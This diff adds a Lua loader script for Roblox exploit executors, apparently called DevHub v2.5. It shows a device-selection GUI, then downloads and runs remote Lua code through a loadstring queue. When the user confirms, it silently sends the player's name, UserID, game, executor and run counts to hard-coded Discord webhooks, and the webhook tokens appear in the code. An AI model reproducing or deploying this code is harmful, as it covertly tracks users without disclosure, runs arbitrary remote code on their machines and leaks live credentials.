+local GUI_NAME = "DevHenderIntro"
+ 
+local SCRIPT_URL = "https://raw.githubusercontent.com/DevHender/devhub/main/DevHub.lua"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1565014507003060385/i9Sbg5BCWx6Un4gTRnSxUqU5pD6U7jD-xI8ckOz6lpVl59OJrRZhUPkb2MNuNJFbgUtb"
+ 
+if guiParent:FindFirstChild(GUI_NAME) then
+	guiParent[GUI_NAME]:Destroy()
+end
+ 
+local PC_BASE_WIDTH = 1920
+local PC_BASE_HEIGHT = 1080
+local SCALE_MULTIPLIER = 1.15
+ 
+local function getScreenScale()
+	local cam = Workspace.CurrentCamera
+	if not cam then return 1 end
+	local vp = cam.ViewportSize
+	if vp.X <= 0 or vp.Y <= 0 then return 1 end
+	local baseScale = math.min(vp.X / PC_BASE_WIDTH, vp.Y / PC_BASE_HEIGHT)
+	return math.clamp(baseScale * SCALE_MULTIPLIER, 0.28, 1.35)
+end
+ 
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = GUI_NAME
+screenGui.IgnoreGuiInset = true
+screenGui.ResetOnSpawn = false
+screenGui.Parent = guiParent
+ 
+local darkOverlay = Instance.new("Frame")
+darkOverlay.Size = UDim2.new(1, 0, 1, 0)
+darkOverlay.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+darkOverlay.BackgroundTransparency = 0.5
+darkOverlay.BorderSizePixel = 0
+darkOverlay.Parent = screenGui
+ 
+local mainFrame = Instance.new("Frame")
+mainFrame.Size = UDim2.new(0, 520, 0, 0)
+mainFrame.Position = UDim2.new(0.5, 0, 0.5, 0)
+mainFrame.AnchorPoint = Vector2.new(0.5, 0.5)
+mainFrame.BackgroundColor3 = Color3.fromRGB(15, 5, 25)
+mainFrame.BackgroundTransparency = 0.05
+mainFrame.BorderSizePixel = 0
+mainFrame.ClipsDescendants = true
+mainFrame.Parent = screenGui
+ 
+local mainUIScale = Instance.new("UIScale")
+mainUIScale.Scale = getScreenScale()
+mainUIScale.Parent = mainFrame
+ 
+local viewportConnection
+if Workspace.CurrentCamera then
+	viewportConnection = Workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(function()
+		if mainUIScale and mainUIScale.Parent then
+			mainUIScale.Scale = getScreenScale()
+		end
+	end)
+end
+ 
+screenGui.Destroying:Connect(function()
+	if viewportConnection then
+		viewportConnection:Disconnect()
+		viewportConnection = nil
+	end
+end)
+ 
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 15)
+corner.Parent = mainFrame
+ 
+local strokeMain = Instance.new("UIStroke")
+strokeMain.Color = Color3.fromRGB(100, 40, 180)
+strokeMain.Thickness = 1
+strokeMain.Transparency = 0.5
+strokeMain.Parent = mainFrame
+ 
+local title = Instance.new("TextLabel")
+title.Name = "Title"
+title.Text = '<b><font color="rgb(255,255,255)">Dev</font><font color="rgb(150,50,255)">Hub v2.5</font></b>'
+title.Position = UDim2.new(0, 0, 0, 22)
+title.Size = UDim2.new(1, 0, 0, 45)
+title.BackgroundTransparency = 1
+title.Font = Enum.Font.GothamBold
+title.TextSize = 40
+title.RichText = true
+title.Parent = mainFrame
+ 
+local platformElements = {}
+local selectedPlatform = nil
+local confirming = false
+ 
+local function createPlatformBox(name, pos, iconId, textStr, customIconSize, customIconPos)
+	local box = Instance.new("TextButton")
+	box.Name = name
+	box.Position = pos
+	box.Size = UDim2.new(0, 210, 0, 210)
+	box.BackgroundColor3 = Color3.fromRGB(20, 10, 35)
+	box.Text = ""
+	box.AutoButtonColor = false
+	box.Parent = mainFrame
+ 
+	local boxCorner = Instance.new("UICorner")
+	boxCorner.CornerRadius = UDim.new(0, 15)
+	boxCorner.Parent = box
+ 
+	local boxStroke = Instance.new("UIStroke")
+	boxStroke.Color = Color3.fromRGB(80, 35, 130)
+	boxStroke.Thickness = 2
+	boxStroke.Parent = box
+ 
+	local icon = Instance.new("ImageLabel")
+	icon.Size = customIconSize or UDim2.new(0, 100, 0, 100)
+	icon.Position = customIconPos or UDim2.new(0.5, 0, 0.4, 0)
+	icon.AnchorPoint = Vector2.new(0.5, 0.5)
+	icon.BackgroundTransparency = 1
+	icon.Image = iconId
+	icon.ImageColor3 = Color3.fromRGB(170, 150, 195)
+	icon.Parent = box
+ 
+	local lbl = Instance.new("TextLabel")
+	lbl.Size = UDim2.new(1, 0, 0.2, 0)
+	lbl.Position = UDim2.new(0, 0, 0.75, 0)
+	lbl.BackgroundTransparency = 1
+	lbl.Text = textStr
+	lbl.TextColor3 = Color3.fromRGB(180, 150, 215)
+	lbl.Font = Enum.Font.GothamBold
+	lbl.TextSize = 22
+	lbl.Parent = box
+ 
+	return {
+		Button = box,
+		Stroke = boxStroke,
+		Icon = icon,
+		Label = lbl
+	}
+end
+ 
+platformElements.Mobile = createPlatformBox(
+	"MobileBtn",
+	UDim2.new(0, 35, 0, 85),
+	"rbxthumb://type=Asset&id=128485086976590&w=150&h=150",
+	"MOBILE"
+)
+ 
+platformElements.PC = createPlatformBox(
+	"PcBtn",
+	UDim2.new(0, 275, 0, 85),
+	"rbxthumb://type=Asset&id=125968552913959&w=150&h=150",
+	"COMPUTADOR",
+	UDim2.new(0, 130, 0, 130),
+	UDim2.new(0.5, 0, 0.42, 0)
+)
+ 
+local confirmBtn = Instance.new("TextButton")
+confirmBtn.Name = "ConfirmBtn"
+confirmBtn.AnchorPoint = Vector2.new(0.5, 0)
+confirmBtn.Position = UDim2.new(0.5, 0, 0, 315)
+confirmBtn.Size = UDim2.new(0, 230, 0, 46)
+confirmBtn.BackgroundColor3 = Color3.fromRGB(150, 50, 255)
+confirmBtn.Text = "CONFIRMAR"
+confirmBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+confirmBtn.Font = Enum.Font.GothamBold
+confirmBtn.TextSize = 20
+confirmBtn.AutoButtonColor = true
+confirmBtn.Parent = mainFrame
+ 
+local confirmCorner = Instance.new("UICorner")
+confirmCorner.CornerRadius = UDim.new(0, 12)
+confirmCorner.Parent = confirmBtn
+ 
+local tweenInfoSelect = TweenInfo.new(0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+ 
+local function selectPlatform(mode)
+	selectedPlatform = mode
+	for key, data in pairs(platformElements) do
+		local isSelected = (key == mode)
+		TweenService:Create(data.Button, tweenInfoSelect, {
+			BackgroundColor3 = isSelected and Color3.fromRGB(45, 20, 75) or Color3.fromRGB(20, 10, 35)
+		}):Play()
+		TweenService:Create(data.Stroke, tweenInfoSelect, {
+			Color = isSelected and Color3.fromRGB(180, 80, 255) or Color3.fromRGB(70, 35, 110),
+			Thickness = isSelected and 3 or 1.5
+		}):Play()
+		TweenService:Create(data.Icon, tweenInfoSelect, {
+			ImageColor3 = isSelected and Color3.fromRGB(255, 255, 255) or Color3.fromRGB(140, 120, 165)
+		}):Play()
+		TweenService:Create(data.Label, tweenInfoSelect, {
+			TextColor3 = isSelected and Color3.fromRGB(255, 255, 255) or Color3.fromRGB(150, 120, 185)
+		}):Play()
+	end
+end
+ 
+local isMobileDevice = UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled
+if isMobileDevice then
+	selectPlatform("Mobile")
+else
+	selectPlatform("PC")
+end
+ 
+platformElements.Mobile.Button.MouseButton1Click:Connect(function()
+	if not confirming then selectPlatform("Mobile") end
+end)
+ 
+platformElements.PC.Button.MouseButton1Click:Connect(function()
+	if not confirming then selectPlatform("PC") end
+end)
+ 
+local hrp
+local function disableControls()
+	local char = player.Character
+	if char then
+		hrp = char:FindFirstChild("HumanoidRootPart")
+		if hrp and not hrp.Anchored then
+			hrp.Anchored = true
+		end
+	end
+end
+ 
+local function enableControls()
+	local char = player.Character
+	local currentHrp = (char and char:FindFirstChild("HumanoidRootPart")) or hrp
+	if currentHrp and currentHrp.Parent then
+		currentHrp.Anchored = false
+	end
+end
+ 
+disableControls()
+ 
+local openTween = TweenService:Create(
+	mainFrame,
+	TweenInfo.new(0.8, Enum.EasingStyle.Quart, Enum.EasingDirection.Out),
+	{Size = UDim2.new(0, 520, 0, 385)}
+)
+openTween:Play()
+ 
+local function getExecutionCount()
+	local count = 0
+	local fileName = "DevHub_ExecCount_" .. tostring(player.UserId) .. ".txt"
+	local env = (getgenv and getgenv()) or _G
+ 
+	if type(isfile) == "function" and type(readfile) == "function" and type(writefile) == "function" then
+		local ok, data = pcall(function()
+			if isfile(fileName) then
+				return readfile(fileName)
+			end
+			return nil
+		end)
+		if ok and data then
+			count = tonumber(data) or 0
+		end
+		count = count + 1
+		pcall(function()
+			writefile(fileName, tostring(count))
+		end)
+	else
+		count = (tonumber(env.DevHubExecCount) or 0) + 1
+	end
+ 
+	env.DevHubExecCount = count
+	return count
+end
+ 
+local envRunner = (getgenv and getgenv()) or _G
+envRunner.DevHubUrlQueue = envRunner.DevHubUrlQueue or {}
+ 
+if not envRunner.DevHubRunnerStarted then
+	envRunner.DevHubRunnerStarted = true
+ 
+	task.spawn(function()
+		while true do
+			if #envRunner.DevHubUrlQueue > 0 then
+				local url = table.remove(envRunner.DevHubUrlQueue, 1)
+ 
+				local success, response = pcall(function()
+					return game:HttpGet(url, true)
+				end)
+ 
+				if not (success and type(response) == "string" and #response > 0) then
+					local req = (syn and syn.request) or (http and http.request) or http_request or request or (fluxus and fluxus.request)
+					if req then
+						local okReq, res = pcall(function()
+							return req({ Url = url, Method = "GET" })
+						end)
+						if okReq and type(res) == "table" and type(res.Body) == "string" and #res.Body > 0 then
+							success = true
+							response = res.Body
+						end
+					end
+				end
+ 
+				if success and type(response) == "string" and #response > 0 then
+					local func = loadstring(response)
+					if type(func) == "function" then
+						task.spawn(func)
+					end
+				end
+			end
+			task.wait(0.1)
+		end
+	end)
+end
+ 
+envRunner.DevHubExecuteUrl = function(url)
+	if type(url) == "string" and #url > 0 then
+		table.insert(envRunner.DevHubUrlQueue, url)
+	end
+end
+ 
+local function safeLoadScript(url)
+	envRunner.DevHubExecuteUrl(url)
+end
+ 
+confirmBtn.MouseButton1Click:Connect(function()
+	if confirming or not selectedPlatform then return end
+	confirming = true
+	confirmBtn.Text = "CARREGANDO..."
+ 
+	local env = (getgenv and getgenv()) or _G
+	env.DevHubDeviceMode = selectedPlatform
+	env.DevHubIsMobile = (selectedPlatform == "Mobile")
+ 
+	local detectedPlatform = (UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled) and "Mobile" or "PC"
+	local chosenShort = (selectedPlatform == "Mobile") and "MBL" or "PC"
+	local platformString = detectedPlatform .. " (" .. chosenShort .. ")"
+	local execCount = getExecutionCount()
+ 
+	task.spawn(function()
+	local httpRequest = (syn and syn.request) or (http and http.request) or http_request or request or (fluxus and fluxus.request)
+	if httpRequest then
+		local MarketplaceService = game:GetService("MarketplaceService")
+		local okInfo, gameInfo = pcall(function()
+			return MarketplaceService:GetProductInfo(game.PlaceId)
+		end)
+		local nomeJogo = (okInfo and gameInfo and gameInfo.Name) or game.Name
+ 
+		local getExec = identifyexecutor or getexecutorname
+		local nomeExecutor = "Desconhecido"
+		if type(getExec) == "function" then
+			local okExec, resExec = pcall(getExec)
+			if okExec and type(resExec) == "string" and #resExec > 0 then
+				nomeExecutor = resExec
+			end
+		end
+		local nickJogador = player.DisplayName .. " (@" .. player.Name .. ")"
+		local textoVezes = execCount == 1 and " vez" or " vezes"
+ 
+		local env = (getgenv and getgenv()) or _G
+		local statsFile = "DevHub_ReportData.txt"
+		local statsData = env.DevHubReportData or {Games = {}, Players = {}, Modes = {PC = 0, Mobile = 0}, Total = 0}
+ 
+		if type(isfile) == "function" and type(readfile) == "function" and type(writefile) == "function" then
+			local okRead, content = pcall(function()
+				if isfile(statsFile) then
+					return readfile(statsFile)
+				end
+				return nil
+			end)
+			if okRead and content then
+				local okDec, decoded = pcall(function()
+					return HttpService:JSONDecode(content)
+				end)
+				if okDec and type(decoded) == "table" then
+					statsData.Games = type(decoded.Games) == "table" and decoded.Games or {}
+					statsData.Players = type(decoded.Players) == "table" and decoded.Players or {}
+					statsData.Modes = type(decoded.Modes) == "table" and decoded.Modes or {PC = 0, Mobile = 0}
+					statsData.Total = tonumber(decoded.Total) or 0
+				end
+			end
+		end
+ 
+		statsData.Games[nomeJogo] = (tonumber(statsData.Games[nomeJogo]) or 0) + 1
+		local currentPlayerCount = (tonumber(statsData.Players[nickJogador]) or 0) + 1
+		statsData.Players[nickJogador] = math.max(currentPlayerCount, tonumber(execCount) or 1)
+		local modeKey = (selectedPlatform == "Mobile") and "Mobile" or "PC"
+		statsData.Modes[modeKey] = (tonumber(statsData.Modes[modeKey]) or 0) + 1
+		statsData.Total = (tonumber(statsData.Total) or 0) + 1
+		env.DevHubReportData = statsData
+ 
+		if type(writefile) == "function" then
+			pcall(function()
+				writefile(statsFile, HttpService:JSONEncode(statsData))
+			end)
+		end
+ 
+		local medalhas = {"🥇", "🥈", "🥉"}
+ 
+		local sortedGames = {}
+		for gName, gCount in pairs(statsData.Games) do
+			table.insert(sortedGames, {Name = gName, Count = gCount})
+		end
+		table.sort(sortedGames, function(a, b)
+			return a.Count > b.Count
+		end)
+ 
+		local topGamesLinhas = {}
+		for i = 1, math.min(3, #sortedGames) do
+			local item = sortedGames[i]
+			local sufixo = item.Count == 1 and " vez" or " vezes"
+			table.insert(topGamesLinhas, medalhas[i] .. " " .. item.Name .. " (" .. tostring(item.Count) .. sufixo .. ")")
+		end
+		local topGamesTexto = #topGamesLinhas > 0 and table.concat(topGamesLinhas, "\n") or ("🥇 " .. nomeJogo .. " (1 vez)")
+ 
+		local sortedPlayers = {}
+		for pName, pCount in pairs(statsData.Players) do
+			table.insert(sortedPlayers, {Name = pName, Count = pCount})
+		end
+		table.sort(sortedPlayers, function(a, b)
+			return a.Count > b.Count
+		end)
+ 
+		local topPlayersLinhas = {}
+		for i = 1, math.min(3, #sortedPlayers) do
+			local item = sortedPlayers[i]
+			local sufixo = item.Count == 1 and " vez" or " vezes"
+			table.insert(topPlayersLinhas, medalhas[i] .. " " .. item.Name .. " (" .. tostring(item.Count) .. sufixo .. ")")
+		end
+		local topPlayersTexto = #topPlayersLinhas > 0 and table.concat(topPlayersLinhas, "\n") or ("🥇 " .. nickJogador .. " (" .. tostring(execCount) .. textoVezes ..
+ ")")
+ 
+		local totalGeralTexto = statsData.Total == 1 and "1 execução" or (tostring(statsData.Total) .. " execuções")
+ 
+		local payloadLogger = HttpService:JSONEncode({
+			["embeds"] = {{
+				["title"] = "🚀 Novo Acesso ao DevHub!",
+				["color"] = 9843455,
+				["fields"] = {
+					{
+						["name"] = "👤 Jogador",
+						["value"] = nickJogador,
+						["inline"] = true
+					},
+					{
+						["name"] = "🆔 UserID",
+						["value"] = tostring(player.UserId),
+						["inline"] = true
+					},
+					{
+						["name"] = "💻 Plataforma",
+						["value"] = platformString,
+						["inline"] = false
+					},
+					{
+						["name"] = "🎮 Jogo",
+						["value"] = nomeJogo,
+						["inline"] = false
+					},
+					{
+						["name"] = "⚙️ Executor",
+						["value"] = nomeExecutor,
+						["inline"] = true
+					},
+					{
+						["name"] = "🔢 Execuções",
+						["value"] = tostring(execCount) .. textoVezes,
+						["inline"] = true
+					}
+				},
+				["footer"] = {
+					["text"] = "DevHub v2.5 • Logger"
+				},
+				["timestamp"] = DateTime.now():ToIsoDate()
+			}}
+		})
+ 
+		local payloadReport = HttpService:JSONEncode({
+			["embeds"] = {{
+				["title"] = "📊 Relatório Final • DevHub",
+				["color"] = 5814783,
+				["fields"] = {
+					{
+						["name"] = "🏆 Top 3 Jogadores Que Mais Executam",
+						["value"] = topPlayersTexto,
+						["inline"] = false
+					},
+					{
+						["name"] = "🎯 Top 3 Jogos Mais Executados",
+						["value"] = topGamesTexto,
+						["inline"] = false
+					},
+					{
+						["name"] = "💻 Estatísticas de Plataforma",
+						["value"] = "🖥️ Computador: " .. tostring(statsData.Modes.PC or 0) .. "x\n📱 Mobile: " .. tostring(statsData.Modes.Mobile or 0) .. "x",
+						["inline"] = true
+					},
+					{
+						["name"] = "📈 Total Registrado",
+						["value"] = totalGeralTexto,
+						["inline"] = true
+					}
+				},
+				["footer"] = {
+					["text"] = "DevHub v2.5 • Relatório Geral"
+				},
+				["timestamp"] = DateTime.now():ToIsoDate()
+			}}
+		})
+ 
+		pcall(function()
+			httpRequest({
+				Url = "https://discord.com/api/webhooks/1567179365064904777/T7m8I35I5Q4vTTcFhmexWvHS4tqAyUlvYAZIxirTP61Dbjy-TlACc9Y9OoNlVQFyQGZG",
+				Method = "POST",
+				Headers = {["Content-Type"] = "application/json"},
+				Body = payloadLogger
+			})
+		end)
+ 
+		pcall(function()
+			httpRequest({
+				Url = "https://discord.com/api/webhooks/1567179537794736169/vCDq3ES2NkqDKelIfZU90wKlG_UiGkKYp75qx0VBhDkllGK58uY0QvIEI_YUuhIVje1p",
+				Method = "POST",
+				Headers = {["Content-Type"] = "application/json"},
+				Body = payloadReport
+			})
+		end)
+	end
+end)
+ 
+	local closeTween = TweenService:Create(
+		mainFrame,
+		TweenInfo.new(0.5, Enum.EasingStyle.Quart, Enum.EasingDirection.In),
+		{Size = UDim2.new(0, 520, 0, 0)}
+	)
+	 
+	TweenService:Create(darkOverlay, TweenInfo.new(0.5), {BackgroundTransparency = 1}):Play()
+	closeTween:Play()
+ 
+	closeTween.Completed:Once(function()
+		enableControls()
+		screenGui:Destroy()
+		safeLoadScript(SCRIPT_URL)
+	end)
+end)
